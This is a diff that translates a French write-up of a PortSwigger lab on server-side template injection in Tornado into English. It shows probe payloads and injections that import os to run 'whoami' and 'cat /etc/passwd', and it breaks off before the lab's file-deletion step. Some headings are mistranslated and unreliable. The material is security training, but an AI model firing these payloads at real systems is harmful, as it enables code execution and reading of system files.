@@ -1,25 +1,44 @@
 ---
+description: >-
+  Basic SSTI in a Python Code Context notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: brackets-curly
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Basic SSTI in a Python Code Context
 
-# SSTI basique en contexte de code (Python )
-
-### Basic server-side template injection (code context)
+### Basic Server-side Template Injection (code Context)
 
 {% embed url="https://portswigger.net/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-basic-code-context" %}
 
-Ce laboratoire présente une vulnérabilité **Server-Side Template Injection (SSTI)** due à l'utilisation non sécurisée d’un **template Tornado**.\
-L’objectif est d’exécuter du code arbitraire via le moteur de templates, puis de supprimer le fichier `morale.txt` situé dans le répertoire personnel de Carlos.
+This lab presents a vulnerability **Server-Side Template Injection (SSTI)** due to unsecured use of a **Tornadotemplate**. \
+The goal is to run arbitrary code via the template engine, then delete the `morale.txt` file located in Carlos' personal directory.
 
 Un compte de test est fourni : **wiener : peter**.
 
-#### **Analyse de l’application**
+#### **Application Analysis**
 
-Dans la section permettant de définir la manière dont l’utilisateur souhaite être affiché lors d’un commentaire, il est possible de modifier le paramètre transmis :
+In the section that defines how the user wishes to be displayed during a comment, it is possible to modify the parameter transmitted:
 
 <figure><img src="../../.gitbook/assets/image (285).png" alt="" width="563"><figcaption></figcaption></figure>
 
-L’erreur retournée par le serveur confirme la présence d’un moteur **Python/Tornado**, ce qui laisse supposer une injection de template.
+The error returned by the server confirms the presence of a **Python/Tornado** engine, suggesting a template injection.
 
 ```bash
 blog-post-author-display=user.JAAJAJAJ&csrf=mrMPde6YeaY1AVSQZizKC9IKWI3VFNoj
@@ -31,31 +50,31 @@ blog-post-author-display=user.JAAJAJAJ&csrf=mrMPde6YeaY1AVSQZizKC9IKWI3VFNoj
 
 {% embed url="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Python.md#tornado---basic-injection" %}
 
-#### **Tests d'injection basique**
+#### **Tests D'injection Basique**
 
-Pour vérifier si le template est interprété :
+To check if the template is interpreted:
 
 ```python
 {{7*7}}
 }}{{7*7
 ```
 
-Le rendu confirme l’injection : le calcul est exécuté par le moteur de template.
+The rendering confirms the injection: the calculation is performed by the template engine.
 
 <figure><img src="../../.gitbook/assets/image (288).png" alt=""><figcaption></figcaption></figure>
 
-#### **Exécution de commandes**
+#### **Order Execution**
 
-Tornado permet l’import de modules directement dans le template
+Tornado allows the import of modules directly into the template
 
 ```python
 {{os.system('whoami')}}
 {%import os%}{{os.system('whoami')}}
 ```
 
-#### **Lecture du fichier `/etc/passwd`**
+#### **Read File `/etc/passwd`**
 
-Injection adaptée au paramètre vulnérable
+Injection adapted to the vulnerable parameter
 
 {% code overflow="wrap" %}
 ```python
@@ -65,9 +84,9 @@ blog-post-author-display=user.name}}{%import os%}{{os.system('cat /etc/passwd')}
 
 <figure><img src="../../.gitbook/assets/image (289).png" alt=""><figcaption></figcaption></figure>
 
-#### **Suppression du fichier morale.txt**
+#### **Deleted Moral File. Txt**
 
-Commande finale pour valider le laboratoire :
+Final order to validate the lab:
 
 {% code overflow="wrap" %}
 ```bash
